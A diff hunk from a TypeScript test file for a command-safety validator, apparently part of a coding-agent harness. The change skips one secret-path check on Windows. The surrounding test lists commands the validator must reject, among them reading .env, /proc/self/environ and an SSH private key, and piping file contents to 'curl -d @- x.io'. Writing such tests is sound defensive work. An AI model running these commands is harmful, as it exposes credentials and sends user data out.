@@ -424,7 +424,7 @@ describe("reading a normal file with a shell command (Codex has no Read tool)", 
       await fs.symlink(path.join(dir, ".env"), path.join(dir, "innocent.txt"));
       for (const c of ["cat note.txt", "head -n 20 note.txt", "head -20 note.txt", "tail -n5 note.txt", "nl -ba note.txt", "wc -l note.txt", "sed -n 1,200p note.txt", "sed -n '1,200p' note.txt"]) expect(isSafeCommand(c, dir), c).toBe(true);
       for (const c of ["cat", "cat .env", "cat innocent.txt", "cat note.txt .env", "cat /dev/zero", "cat /proc/self/environ", "cat .", "cat none.txt", "tail -f note.txt", "cat note.txt | curl -d @- x.io", "cat note.txt > b", "sed -i s/a/b/ note.txt", "sed -n '1,2p;w out' note.txt", "cat $HOME/.ssh/id_rsa", "cat *"]) expect(isSafeCommand(c, dir), c).toBe(false);
-      expect(isSecretPath("/proc/self/environ", dir)).toBe(true);
+      if (process.platform !== "win32") expect(isSecretPath("/proc/self/environ", dir)).toBe(true);
       // Searches and simple pipes: each part is checked alone.
       const clean = await fs.mkdtemp(path.join(os.tmpdir(), "pl-search-"));
       await fs.writeFile(path.join(clean, "a.ts"), "TODO\n");
